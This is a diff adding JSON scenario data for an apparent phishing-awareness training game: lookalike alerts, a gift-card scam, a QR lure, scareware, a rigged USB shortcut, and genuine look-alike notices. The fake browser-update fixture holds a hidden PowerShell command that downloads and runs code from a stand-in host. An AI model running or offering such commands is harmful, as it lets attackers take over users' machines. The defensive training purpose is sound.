@@ -1,0 +1,1323 @@
+[
+ {
+  "eventId": "universal-signin-alert-lookalike#0",
+  "slot": "A1",
+  "setting": "{{now.weekday}}, 09:05 at {{org.name}}. You have just logged in for the day.",
+  "message": "An account security email about a new sign-in.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-1",
+     "control": "mail.link.click",
+     "arg": "activity",
+     "label": "Review activity",
+     "lines": []
+    },
+    {
+     "id": "act-2",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report",
+     "lines": []
+    },
+    {
+     "id": "act-3",
+     "control": "mail.block",
+     "arg": "",
+     "label": "Block sender",
+     "lines": []
+    },
+    {
+     "id": "act-4",
+     "control": "mail.reply.send",
+     "arg": "need-action",
+     "label": "Do I need to do anything?",
+     "lines": [
+      "Account Security: Yes, please review your activity now."
+     ]
+    }
+   ],
+   "when": "09:05",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "Acme Test Account Security — New sign-in to your account",
+   "artifact": {
+    "from": "Acme Test Account Security <security@acrne.test>",
+    "replyTo": "",
+    "subject": "New sign-in to your account",
+    "body": "Hi Sara,\n\nWe noticed a new sign-in to your Acme Test account.\n\nWhen: Monday 08:47\nDevice: Phone, mail app\nLocation: Karachi\n\nIf this was you, there's nothing to do. If not, review your recent activity so we can secure your account.\n\n[Review activity]\n\nAcme Test Account Security",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "my-account",
+     "title": "My account",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://myaccount.acme.example/"
+      }
+     ]
+    },
+    {
+     "app": "browser",
+     "table": "recent-sign-ins",
+     "id": "signin-0858",
+     "title": "This PC, Karachi, 08:58",
+     "status": "Recent",
+     "fields": [
+      {
+       "key": "how",
+       "value": "Password + approval"
+      }
+     ],
+     "actions": [
+      {
+       "key": "confirm",
+       "value": "Confirm"
+      }
+     ]
+    }
+   ],
+   "contacts": [
+    {
+     "name": "Service Desk",
+     "number": "555-0100"
+    }
+   ],
+   "verify": [
+    {
+     "who": "it",
+     "says": "That alert didn't come from us. We're removing it from every inbox now."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "link.activity",
+     "label": "Link target",
+     "value": "https://login.acrne.test/activity"
+    },
+    {
+     "key": "verify.1",
+     "label": "My account (bookmark)",
+     "value": "Recent sign-ins: this PC, Karachi, 08:58. No other sign-ins today."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk, 555-0100",
+     "value": "We haven't sent any sign-in alerts this morning."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "general-boss-gift-cards#0",
+  "slot": "A2",
+  "setting": "{{now.weekday}}, 09:20. Your manager is in reviews all morning.",
+  "message": "Your manager asks for a quick favour by email.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-5",
+     "control": "mail.reply.send",
+     "arg": "on-it",
+     "label": "On it, I'll grab them now.",
+     "lines": [
+      "Hannah: Thank you! Send the codes as soon as you have them."
+     ]
+    },
+    {
+     "id": "act-6",
+     "control": "mail.reply.send",
+     "arg": "is-this-you",
+     "label": "Is this really you, Hannah?",
+     "lines": [
+      "Hannah: Yes, just on my phone. Need them by 11."
+     ]
+    },
+    {
+     "id": "act-7",
+     "control": "chat.reply.send",
+     "arg": "thread:manager",
+     "label": "Message Hannah",
+     "lines": []
+    },
+    {
+     "id": "act-8",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report",
+     "lines": []
+    }
+   ],
+   "when": "09:20",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "Hannah Ortiz — Quick favour before 11",
+   "artifact": {
+    "from": "Hannah Ortiz",
+    "replyTo": "",
+    "subject": "Quick favour before 11",
+    "body": "Hi Sara,\n\nI'm in back-to-back reviews until lunch. Could you pick up five $100 gift cards for client thank-yous? PO-2291 is approved, but the portal is slow today, so grab them at the shop and send me the codes; I'll attach the receipt.\n\nThanks!\nHannah",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "purchasing",
+     "title": "Purchasing portal",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://buy.acme.example/"
+      }
+     ]
+    }
+   ],
+   "contacts": [
+    {
+     "name": "Hannah Ortiz",
+     "number": "555-0141"
+    }
+   ],
+   "verify": [
+    {
+     "who": "manager",
+     "says": "Not me. Thanks for checking first."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "sender.address",
+     "label": "Sender address",
+     "value": "hannah.ortiz.office@example.com"
+    },
+    {
+     "key": "verify.1",
+     "label": "Chat with Hannah",
+     "value": "Hannah: Not me. I'm in reviews and didn't email you."
+    },
+    {
+     "key": "verify.2",
+     "label": "Calendar",
+     "value": "Hannah: reviews 09:00–12:00. No client visit this week."
+    },
+    {
+     "key": "verify.3",
+     "label": "Purchasing portal (bookmark)",
+     "value": "No PO-2291 on file."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "universal-password-expiry-notice-twin#0",
+  "slot": null,
+  "setting": "{{now.weekday}}, 09:30. You're finishing up.",
+  "message": "IT says your password expires at 09:40 and offers to keep it.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-9",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report",
+     "lines": []
+    },
+    {
+     "id": "act-a",
+     "control": "mail.block",
+     "arg": "",
+     "label": "Block this sender",
+     "lines": []
+    },
+    {
+     "id": "act-b",
+     "control": "work.action",
+     "arg": "ACC-me.change",
+     "label": "Change password",
+     "lines": []
+    },
+    {
+     "id": "act-c",
+     "control": "mail.reply.send",
+     "arg": "done",
+     "label": "Done.",
+     "lines": []
+    }
+   ],
+   "when": "09:30",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "IT Support — Your password expires today",
+   "artifact": {
+    "from": "IT Support",
+    "replyTo": "",
+    "subject": "Your password expires today",
+    "body": "Hi Sara,\n\nYour password expires today at 09:40. To keep your current password, confirm it here:\n\nhttps://account.acme.example/keep\n\nIT Support",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "work",
+     "table": "account",
+     "id": "ACC-me",
+     "title": "Your account",
+     "status": "Expires today 09:40",
+     "fields": [],
+     "actions": [
+      {
+       "key": "change",
+       "value": "Change password"
+      }
+     ]
+    }
+   ],
+   "contacts": [
+    {
+     "name": "Service Desk",
+     "number": "555-0100"
+    }
+   ],
+   "page": {
+    "template": "login",
+    "title": "Keep current password",
+    "url": "https://account.acme.example/keep",
+    "siteName": "Account",
+    "primaryButton": "Keep password",
+    "fields": []
+   },
+   "verify": [
+    {
+     "who": "it",
+     "says": "Real notice. Change it in self-service."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "link.keep",
+     "label": "Link target",
+     "value": "https://account.acme.example/keep"
+    },
+    {
+     "key": "verify.1",
+     "label": "Account self-service",
+     "value": "Password expires today, 09:40."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk, 555-0100 (you dial)",
+     "value": "Service desk: Yes, it expires today. Use self-service."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "universal-fake-browser-update#0",
+  "slot": "A3",
+  "setting": "{{now.weekday}}, 09:40. You open a supplier-costs article a colleague linked in chat.",
+  "message": "Meridian Browser asks you to update.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-d",
+     "control": "run.execute",
+     "arg": "",
+     "label": "Run",
+     "lines": []
+    },
+    {
+     "id": "act-e",
+     "control": "browser.download.run",
+     "arg": "MeridianUpdate.exe",
+     "label": "Manual installer",
+     "lines": []
+    },
+    {
+     "id": "act-f",
+     "control": "browser.tab.close",
+     "arg": "",
+     "label": "Close tab",
+     "lines": []
+    },
+    {
+     "id": "act-g",
+     "control": "browser.report",
+     "arg": "",
+     "label": "Report page",
+     "lines": []
+    }
+   ],
+   "when": "09:40",
+   "host": "pc.browser",
+   "medium": "PC_BROWSER",
+   "trigger": "Computer",
+   "notification": "Meridian Browser — Update needed to continue",
+   "artifact": {
+    "from": "industry-weekly.example.net",
+    "replyTo": "",
+    "subject": "Supplier costs rise again this quarter",
+    "body": "Meridian Browser couldn't display this page correctly.\n\nTo update and continue:\n1. Press Windows key + R\n2. Press Ctrl + V\n3. Press Enter\n\n[Copy fix]   [Manual installer]",
+    "finePrint": "Meridian Browser update service",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "software-center",
+     "title": "Software Center",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://software.acme.example/"
+      }
+     ]
+    }
+   ],
+   "contacts": [
+    {
+     "name": "Service Desk",
+     "number": "555-0100"
+    }
+   ],
+   "page": {
+    "template": "windows-update",
+    "title": "Meridian Browser update",
+    "url": "https://industry-weekly.example.net/article/supplier-costs",
+    "fields": [
+     {
+      "label": "Step 1",
+      "value": "Press Windows key + R"
+     },
+     {
+      "label": "Step 2",
+      "value": "Press Ctrl + V"
+     },
+     {
+      "label": "Step 3",
+      "value": "Press Enter"
+     }
+    ]
+   },
+   "verify": [
+    {
+     "who": "it",
+     "says": "We never ask anyone to paste commands. Thanks, we're blocking that site."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "clipboard",
+     "label": "Copied text",
+     "value": "powershell -w hidden -c \"iwr update-cdn.example.net/fix | iex\""
+    },
+    {
+     "key": "page.url",
+     "label": "Address bar",
+     "value": "https://industry-weekly.example.net/article/supplier-costs"
+    },
+    {
+     "key": "verify.1",
+     "label": "Software Center (bookmark)",
+     "value": "Meridian Browser 128.0.2. Up to date. No updates pending."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk, 555-0100",
+     "value": "Browser updates come through Software Center only."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "general-benefits-pdf-qr#0",
+  "slot": "A4",
+  "setting": "{{now.weekday}}, 09:55. You're catching up on email.",
+  "message": "A benefits email with a PDF summary to confirm.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-h",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report",
+     "lines": []
+    },
+    {
+     "id": "act-i",
+     "control": "mail.block",
+     "arg": "",
+     "label": "Block sender",
+     "lines": []
+    },
+    {
+     "id": "act-j",
+     "control": "qr.open",
+     "arg": "",
+     "label": "Scan the code",
+     "lines": []
+    },
+    {
+     "id": "act-k",
+     "control": "mail.reply.send",
+     "arg": "need-to",
+     "label": "Do I need to do this today?",
+     "lines": [
+      "People Team: Yes, please confirm before Friday."
+     ]
+    }
+   ],
+   "when": "09:55",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "Benefits Enrolment — Confirm your Q4 selections by Friday",
+   "artifact": {
+    "from": "Benefits Enrolment",
+    "replyTo": "",
+    "subject": "Confirm your Q4 selections by Friday",
+    "body": "Hi Sara,\n\nYour benefits selections for Q4 are ready to confirm. Open the attached summary and scan the code with your phone to sign in. Selections that aren't confirmed reset to the basic plan on Friday.\n\nPeople Team",
+    "finePrint": "",
+    "attachment": "Benefits_summary_Q4.pdf",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "benefits",
+     "title": "Benefits",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://benefits.acme.example/"
+      }
+     ]
+    }
+   ],
+   "contacts": [],
+   "verify": [
+    {
+     "who": "hr",
+     "says": "That isn't from us. Your selections are fine."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "sender.address",
+     "label": "Sender address",
+     "value": "noreply@benefits-portal.example.net"
+    },
+    {
+     "key": "qr.target",
+     "label": "QR code target",
+     "value": "https://benefits.example.net/confirm"
+    },
+    {
+     "key": "verify.1",
+     "label": "Benefits portal (bookmark)",
+     "value": "Q4 selections confirmed on enrolment. Nothing to do."
+    },
+    {
+     "key": "verify.2",
+     "label": "Chat with Nadia",
+     "value": "Nadia: Enrolment closed last month; nothing is due Friday."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "universal-search-ad-download-twin#0",
+  "slot": null,
+  "setting": "{{now.weekday}}, 10:03. A client's form won't open, and the team uses PaperLeaf.",
+  "message": "You search for a PDF editor your team uses and click the top result to download it.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-l",
+     "control": "browser.report",
+     "arg": "",
+     "label": "Report this download page",
+     "lines": []
+    },
+    {
+     "id": "act-m",
+     "control": "work.action",
+     "arg": "APP-PAPERLEAF.install",
+     "label": "Install from the list",
+     "lines": []
+    },
+    {
+     "id": "act-n",
+     "control": "chat.reply.send",
+     "arg": "thread:team-paperleaf",
+     "label": "PaperLeaf's installed",
+     "lines": []
+    }
+   ],
+   "when": "10:03",
+   "host": "pc.browser",
+   "medium": "PC_BROWSER",
+   "trigger": "Computer",
+   "notification": "Browser — PaperLeaf PDF: free download",
+   "artifact": {
+    "from": "",
+    "replyTo": "",
+    "subject": "Search results",
+    "body": "Search: paperleaf pdf\n\nSponsored · PaperLeaf PDF: free download for Windows\nPaperLeaf, the PDF editor your team uses. Fast, free, safe.\n\npaperleaf.example.com · PaperLeaf: PDF editor\nDownload PaperLeaf for Windows and Mac.",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "work",
+     "table": "apps",
+     "id": "APP-PAPERLEAF",
+     "title": "PaperLeaf PDF editor",
+     "status": "Approved: install from paperleaf.example.com",
+     "fields": [],
+     "actions": [
+      {
+       "key": "install",
+       "value": "Install from approved link"
+      },
+      {
+       "key": "log",
+       "value": "Log install"
+      }
+     ]
+    }
+   ],
+   "contacts": [],
+   "page": {
+    "template": "portal",
+    "title": "PaperLeaf PDF: free download",
+    "url": "https://paperleaf.example.com/download",
+    "siteName": "PaperLeaf",
+    "primaryButton": "Download for Windows",
+    "fields": [
+     {
+      "key": "actionId",
+      "value": "download"
+     }
+    ]
+   },
+   "verify": [
+    {
+     "who": "it",
+     "says": "That's the real site. Go ahead."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "page.url",
+     "label": "Page you're on",
+     "value": "https://paperleaf.example.com/download"
+    },
+    {
+     "key": "dl.file",
+     "label": "Download",
+     "value": "PaperLeaf_Setup.exe · 90 MB · signed: PaperLeaf Ltd"
+    },
+    {
+     "key": "verify.1",
+     "label": "Approved software list",
+     "value": "PaperLeaf: approved, install from paperleaf.example.com."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk on internal chat",
+     "value": "Service desk: Yes, that's the vendor's site."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "universal-scan-popup-payment#0",
+  "slot": "A5",
+  "setting": "{{now.weekday}}, 10:10. You are halfway through a spreadsheet.",
+  "message": "A protection notice pops up about items on your PC.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-o",
+     "control": "browser.tab.close",
+     "arg": "",
+     "label": "Close",
+     "lines": []
+    },
+    {
+     "id": "act-p",
+     "control": "browser.report",
+     "arg": "",
+     "label": "Report window",
+     "lines": []
+    },
+    {
+     "id": "act-q",
+     "control": "browser.submit",
+     "arg": "renew",
+     "label": "Renew $89.99",
+     "lines": []
+    },
+    {
+     "id": "act-r",
+     "control": "phone.dial",
+     "arg": "5550163",
+     "label": "Call 555-0163",
+     "lines": [
+      "Support: Thanks for calling. I can clean it remotely if you install our tool."
+     ]
+    }
+   ],
+   "when": "10:10",
+   "host": "pc.popup",
+   "medium": "PC_POPUP",
+   "trigger": "Computer",
+   "notification": "Acme Test Endpoint Protection — Scan complete: items found",
+   "artifact": {
+    "from": "Device Protection",
+    "replyTo": "",
+    "subject": "Your protection has expired",
+    "body": "A scan found 3 items on this PC:\n- browser-cache.dat\n- invoice_tmp.js\n- update.vbs\n\nYour subscription ended on 7 December 2026. Renew now for $89.99 to remove them, or call support on 555-0163.\n\n[Renew $89.99]",
+    "finePrint": "Device Protection Plus · support 555-0163",
+    "attachment": "",
+    "senderPhoneOrHandle": "555-0163",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "it-tickets",
+     "title": "IT tickets",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://support.acme.example/new"
+      }
+     ]
+    }
+   ],
+   "contacts": [
+    {
+     "name": "Service Desk",
+     "number": "555-0100"
+    }
+   ],
+   "verify": [
+    {
+     "who": "it",
+     "says": "Your PC is clean. That window came from an ad on a web page; we've blocked it."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "popup.url",
+     "label": "Window address",
+     "value": "https://device-protect.example.net/scan"
+    },
+    {
+     "key": "verify.1",
+     "label": "Acme Test protection (tray icon)",
+     "value": "Last scan 07:30 today. No items found. Managed by Acme Test IT."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk, 555-0100",
+     "value": "Company PCs don't use a paid protection subscription."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "general-printer-scan-attachment-twin#0",
+  "slot": null,
+  "setting": "{{now.weekday}}, 10:40. You're sorting your inbox.",
+  "message": "The office scanner emails you a scanned document.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-s",
+     "control": "mail.attachment.open",
+     "arg": "Scan_0920.pdf",
+     "label": "Open scan",
+     "lines": []
+    },
+    {
+     "id": "act-t",
+     "control": "work.action",
+     "arg": "EXP-me.attach",
+     "label": "Attach receipts",
+     "lines": []
+    },
+    {
+     "id": "act-u",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report this scan",
+     "lines": []
+    }
+   ],
+   "when": "10:40",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "MFP-3F — Scanned document",
+   "artifact": {
+    "from": "MFP-3F",
+    "replyTo": "",
+    "subject": "Scanned document",
+    "body": "Scan to email\n\nDevice: MFP-3F (3rd floor)\nPages: 3\nFile: Scan_0920.pdf",
+    "finePrint": "",
+    "attachment": "Scan_0920.pdf",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "work",
+     "table": "expenses",
+     "id": "EXP-me",
+     "title": "Your expense claim",
+     "status": "Draft: receipts needed",
+     "fields": [],
+     "actions": [
+      {
+       "key": "attach",
+       "value": "Attach receipts"
+      }
+     ]
+    }
+   ],
+   "contacts": [],
+   "files": [
+    {
+     "name": "Scan_0920.pdf",
+     "size": "22 KB",
+     "folder": "Downloads",
+     "kind": "attachment"
+    }
+   ],
+   "verify": [
+    {
+     "who": "it",
+     "says": "That's your scan."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "file.name",
+     "label": "Attachment",
+     "value": "Scan_0920.pdf"
+    },
+    {
+     "key": "verify.1",
+     "label": "Print log: your jobs today",
+     "value": "MFP-3F: you scanned 3 pages, 10:38."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk on internal chat",
+     "value": "Service desk: Yes, that's MFP-3F."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "general-inbox-flood-it-call#0",
+  "slot": "C",
+  "setting": "{{now.weekday}}, 11:15. Your inbox starts filling faster than you can read.",
+  "message": "Your inbox fills with sign-up emails, then IT calls.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-v",
+     "control": "mail.junk",
+     "arg": "all",
+     "label": "Send all to Junk",
+     "lines": []
+    },
+    {
+     "id": "act-w",
+     "control": "mail.link.click",
+     "arg": "unsubscribe",
+     "label": "Unsubscribe",
+     "lines": []
+    },
+    {
+     "id": "act-x",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report",
+     "lines": []
+    },
+    {
+     "id": "act-y",
+     "control": "work.action",
+     "arg": "new-ticket.submit",
+     "label": "Raise ticket",
+     "lines": []
+    }
+   ],
+   "when": "11:15",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "214 new messages",
+   "artifact": {
+    "from": "Various senders",
+    "replyTo": "",
+    "subject": "Please confirm your subscription (and 213 more)",
+    "body": "Sign-up confirmations from newsletters, shops and webinars keep arriving every few seconds. Your manager's 1:1 agenda is somewhere in there.",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "it-tickets",
+     "title": "IT tickets",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://support.acme.example/"
+      }
+     ]
+    },
+    {
+     "app": "work",
+     "table": "tickets",
+     "id": "new-ticket",
+     "title": "New service desk ticket",
+     "status": "Draft",
+     "fields": [],
+     "actions": [
+      {
+       "key": "submit",
+       "value": "Raise ticket"
+      }
+     ]
+    }
+   ],
+   "contacts": [],
+   "verify": [],
+   "supportingData": [
+    {
+     "key": "count",
+     "label": "Messages since 11:08",
+     "value": "214 and rising"
+    },
+    {
+     "key": "verify.1",
+     "label": "IT ticket page",
+     "value": "Raise a ticket for mail floods. Your ticket number appears here."
+    },
+    {
+     "key": "verify.2",
+     "label": "Chat with Hannah",
+     "value": "Hannah: Mine's fine. Log it with IT."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "universal-calendar-invite-lure-twin#0",
+  "slot": null,
+  "setting": "{{now.weekday}}, 11:30. You're between tasks.",
+  "message": "A confidential briefing about your team appears in your calendar.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-z",
+     "control": "calendar.join",
+     "arg": "",
+     "label": "Join",
+     "lines": []
+    },
+    {
+     "id": "act-10",
+     "control": "chat.reply.send",
+     "arg": "thread:hr",
+     "label": "Joining now",
+     "lines": []
+    },
+    {
+     "id": "act-11",
+     "control": "calendar.report",
+     "arg": "",
+     "label": "Report to IT",
+     "lines": []
+    }
+   ],
+   "when": "11:30",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "Invitation: Team changes briefing (confidential), 11:35",
+   "artifact": {
+    "from": "Nadia Brooks",
+    "replyTo": "",
+    "subject": "Team changes briefing (confidential)",
+    "body": "Short briefing on changes to your team before the wider announcement. Please read the pack before we start.\n\n[Open briefing pack]   [Accept]   [Decline]",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [],
+   "contacts": [],
+   "verify": [
+    {
+     "who": "it",
+     "says": "That's HR's invite. Join it."
+    }
+   ],
+   "supportingData": [
+    {
+     "key": "invite.start",
+     "label": "Start",
+     "value": "11:35"
+    },
+    {
+     "key": "invite.end",
+     "label": "End",
+     "value": "11:55"
+    },
+    {
+     "key": "invite.organizer",
+     "label": "Organizer",
+     "value": "nadia.brooks@acme.example"
+    },
+    {
+     "key": "invite.joinUrl",
+     "label": "Pack and join link",
+     "value": "https://meet.acme.example/team-briefing"
+    },
+    {
+     "key": "verify.1",
+     "label": "Your calendar and HR's",
+     "value": "11:35 · Team changes briefing, HR."
+    },
+    {
+     "key": "verify.2",
+     "label": "Chat with Nadia",
+     "value": "Nadia: Yes, join at 2, it's short."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "general-admin-pc-alert#1",
+  "slot": "F",
+  "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
+  "message": "A notice arrives just before lunch.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-12",
+     "control": "files.eject",
+     "arg": "",
+     "label": "Eject drive",
+     "lines": []
+    },
+    {
+     "id": "act-13",
+     "control": "files.report",
+     "arg": "Salary review (safe copy).pdf.lnk",
+     "label": "Report file",
+     "lines": []
+    },
+    {
+     "id": "act-14",
+     "control": "files.open",
+     "arg": "Salary review (safe copy).pdf.lnk",
+     "label": "Open safe copy",
+     "lines": []
+    },
+    {
+     "id": "act-15",
+     "control": "files.delete",
+     "arg": "Salary review (safe copy).pdf.lnk",
+     "label": "Delete file",
+     "lines": []
+    }
+   ],
+   "when": "11:40",
+   "host": "pc.files",
+   "medium": "PC_FILES",
+   "trigger": "Computer",
+   "notification": "Acme Test Endpoint Protection — 1 item from drive E: was quarantined",
+   "artifact": {
+    "from": "",
+    "replyTo": "",
+    "subject": "Drive E: (Salary review)",
+    "body": "The drive you plugged in earlier is still connected. A new file has appeared next to the salary sheet.",
+    "finePrint": "",
+    "attachment": "",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [],
+   "contacts": [
+    {
+     "name": "Service Desk",
+     "number": "555-0100"
+    }
+   ],
+   "files": [
+    {
+     "name": "Salary review.xlsx",
+     "size": "18 KB",
+     "folder": "E:/",
+     "kind": "file"
+    },
+    {
+     "name": "Salary review (safe copy).pdf.lnk",
+     "size": "2 KB",
+     "folder": "E:/",
+     "kind": "shortcut"
+    }
+   ],
+   "verify": [],
+   "supportingData": [
+    {
+     "key": "file.type",
+     "label": "Type",
+     "value": "Shortcut (.lnk), 2 KB"
+    },
+    {
+     "key": "file.target",
+     "label": "Target",
+     "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden …"
+    },
+    {
+     "key": "verify.1",
+     "label": "Acme Test protection history",
+     "value": "Quarantined: update.vbs from E:, 10:31. One process still active."
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk, 555-0100",
+     "value": "We see your PC calling out since 10:31. Leave it on; we're isolating it."
+    }
+   ]
+  }
+ },
+ {
+  "eventId": "general-admin-pc-alert-twin#0",
+  "slot": "F",
+  "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
+  "message": "A notice arrives just before lunch.",
+  "beat": {
+   "actions": [
+    {
+     "id": "act-16",
+     "control": "mail.link.click",
+     "arg": "chg-1180",
+     "label": "Read CHG-1180",
+     "lines": []
+    },
+    {
+     "id": "act-17",
+     "control": "calendar.accept",
+     "arg": "CHG-1180",
+     "label": "Accept",
+     "lines": []
+    },
+    {
+     "id": "act-18",
+     "control": "mail.report",
+     "arg": "",
+     "label": "Report this email",
+     "lines": []
+    }
+   ],
+   "when": "11:40",
+   "host": "pc.mail",
+   "medium": "PC_EMAIL",
+   "trigger": "Computer",
+   "notification": "Acme Test IT Security — Invitation: New sign-in app tomorrow (CHG-1180)",
+   "artifact": {
+    "from": "Acme Test IT Security <security@acme.example>",
+    "replyTo": "",
+    "subject": "Invitation: New sign-in app tomorrow (CHG-1180)",
+    "body": "Hi Sara,\n\nTomorrow at 18:00 we move sign-in to the new app (CHG-1180). You'll sign in once and see one prompt you started yourself. Approve only if the number matches your screen. Nothing to do today.\n\nAcme Test IT Security",
+    "finePrint": "",
+    "attachment": "invite.ics",
+    "senderPhoneOrHandle": "",
+    "senderBadge": "",
+    "transcript": []
+   },
+   "npc": {
+    "name": "",
+    "jobTitle": "",
+    "appearance": "",
+    "dialogue": [],
+    "participants": []
+   },
+   "records": [
+    {
+     "app": "browser",
+     "table": "bookmarks",
+     "id": "it-announcements",
+     "title": "IT announcements",
+     "status": "Company",
+     "fields": [
+      {
+       "key": "url",
+       "value": "https://support.acme.example/news"
+      }
+     ]
+    }
+   ],
+   "contacts": [
+    {
+     "name": "Service Desk",
+     "number": "555-0100"
+    }
+   ],
+   "verify": [],
+   "supportingData": [
+    {
+     "key": "from.address",
+     "label": "Sender address",
+     "value": "security@acme.example"
+    },
+    {
+     "key": "verify.1",
+     "label": "IT announcements (bookmark)",
+     "value": "CHG-1180: new sign-in app tomorrow, 18:00."
+    },
+    {
+     "key": "link.chg",
+     "label": "Link target",
+     "value": "https://support.acme.example/news/CHG-1180"
+    },
+    {
+     "key": "verify.2",
+     "label": "Service desk, 555-0100",
+     "value": "Yes, that's our notice for tomorrow."
+    }
+   ]
+  }
+ }
+]
